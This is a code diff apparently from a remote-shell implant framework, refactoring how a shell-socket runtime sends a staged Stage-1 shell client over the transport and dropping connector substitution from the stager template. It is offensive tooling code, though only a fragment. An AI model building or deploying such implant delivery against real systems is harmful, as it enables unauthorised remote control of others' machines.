@@ -171,25 +171,30 @@ class ShellSocketRuntime(contract.IImplantRuntime):
             kind=kind,
         )
 
+    def bootstrap_stage1(self, raw_transport: contract.ITransport, /) -> None:
+        """Transmit the Stage-1 shell client (with connector) over the raw transport."""
+
+        if self._implant_config.launcher_kind is not config.LauncherKind.STAGED:
+            return
+
+        stageless_bytes = self._processor.render_launcher(
+            self._implant_config.host,
+            self._implant_config.port,
+            kind=config.LauncherKind.STAGELESS,
+            client_connector=self._client_connector,
+        )
+        stage1_payload = core.decode_staged_payload(stageless_bytes)
+        raw_transport.write(stage1_payload + b"\0")
+
     def create_connection(self, transport: contract.ITransport, /) -> contract.IConnection:
         """Create a shell_socket connection for an accepted transport channel."""
-
-        stage1_payload: bytes | None = None
-        if self._implant_config.launcher_kind is config.LauncherKind.STAGED:
-            stageless_bytes = self._processor.render_launcher(
-                self._implant_config.host,
-                self._implant_config.port,
-                kind=config.LauncherKind.STAGELESS,
-                client_connector=self._client_connector,
-            )
-            stage1_payload = core.decode_staged_payload(stageless_bytes)
 
         return ShellSocketConnection(
             transport,
             self._renderer,
             self._processor,
             timeout=self._implant_config.timeout or config.DEFAULT_CONNECTION_TIMEOUT,
-            stage1_payload=stage1_payload,
+            stage1_payload=None,
         )
 
 
@@ -234,17 +239,12 @@ class ShellSocketProcessor(core.AssetProcessor):
             except OSError as error:
                 raise config.ConnectionError(f"Failed to read stager script: {error}") from error
 
-            with_connector = stager_template.replace(": # DECLUSOR_TRANSPORT_CONNECTOR", connector).replace(
-                "# DECLUSOR_TRANSPORT_CONNECTOR",
-                connector,
-            )
             rendered = util.format_template(
-                with_connector,
+                stager_template,
                 HOST=host,
                 PORT=str(port),
                 DECLUSOR_HOST=host,
                 DECLUSOR_PORT=str(port),
-                DECLUSOR_TRANSPORT_CONNECTOR=connector,
             )
 
             return rendered.strip().encode("utf-8")
